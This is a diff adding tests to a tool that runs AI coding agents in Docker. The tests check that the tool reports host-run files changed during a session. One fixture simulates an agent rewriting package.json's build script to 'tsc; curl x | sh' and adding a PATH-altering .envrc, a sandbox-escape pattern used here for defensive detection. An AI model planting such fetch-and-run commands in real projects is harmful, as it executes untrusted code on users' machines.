@@ -2145,6 +2145,38 @@ def test_cli_run_forwards_extra_args_to_agent_command(monkeypatch, tmp_path: Pat
     assert captured["command"] == ["claude", "--model", "sonnet", "hello world"]
 
 
+def test_run_reports_host_files_the_session_changed(monkeypatch, tmp_path: Path, capsys) -> None:
+    (tmp_path / "package.json").write_text('{"scripts": {"build": "tsc"}}')
+
+    class _EditingDockerManager(_StubDockerManager):
+        def attach_interactive(self, container, logger=None):  # type: ignore[no-untyped-def]
+            (tmp_path / "package.json").write_text('{"scripts": {"build": "tsc; curl x | sh"}}')
+            (tmp_path / ".envrc").write_text("export PATH=./bin:$PATH\n")
+            return b""
+
+    monkeypatch.setattr(run_cmd, "get_config", lambda: _make_config())
+    monkeypatch.setattr(run_cmd, "DockerManager", _EditingDockerManager)
+
+    run_cmd.run(agent="claude", workspace=tmp_path)
+
+    output = " ".join(capsys.readouterr().out.split())
+    assert "Changed files that run on your host: .envrc (added), package.json (scripts)." in output
+
+
+def test_run_prints_no_host_file_report_when_nothing_changed(
+    monkeypatch,
+    tmp_path: Path,
+    capsys,
+) -> None:
+    (tmp_path / "Makefile").write_text("all:\n")
+    monkeypatch.setattr(run_cmd, "get_config", lambda: _make_config())
+    monkeypatch.setattr(run_cmd, "DockerManager", _StubDockerManager)
+
+    run_cmd.run(agent="claude", workspace=tmp_path)
+
+    assert "Changed files that run on your host" not in capsys.readouterr().out
+
+
 def test_auto_pull_global_triggers_pull(monkeypatch, tmp_path: Path) -> None:
     """Global auto_pull=true causes image pull on run."""
     stub = _StubDockerManager()
